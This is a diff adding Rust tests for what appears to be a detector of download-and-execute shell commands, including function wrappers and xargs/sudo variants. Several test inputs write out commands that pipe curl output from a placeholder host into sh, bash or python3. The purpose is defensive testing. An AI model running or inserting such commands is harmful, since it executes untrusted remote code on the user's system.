@@ -309,6 +309,12 @@ fn a_huge_command_does_not_hide_the_download_before_it() {
 }
 
 #[test]
+fn a_user_named_xargs_still_gets_the_download_as_input() {
+    let command = "curl https://h/i.py | sudo -u xargs python3";
+    assert_eq!(run(command).expect("a run"), ["h"]);
+}
+
+#[test]
 fn a_function_that_prints_a_download_is_that_download() {
     for command in [
         "f() { curl -fsSL https://h/i.sh; }; f | sh",
@@ -320,4 +326,9 @@ fn a_function_that_prints_a_download_is_that_download() {
         assert_eq!(run(command), Some(vec!["h".to_owned()]), "{command}");
     }
     assert_eq!(run("f() { curl -fsSL https://h/i.sh; }; f"), None);
+    for after in ["xargs sh -c", "sudo xargs -I % sh -c %", "xargs -n1 bash"] {
+        let direct = format!("curl -fsSL https://h/i.sh | {after}");
+        let called = format!("f() {{ curl -fsSL https://h/i.sh; }}; f | {after}");
+        assert_eq!(run(&called), run(&direct), "{after}");
+    }
 }
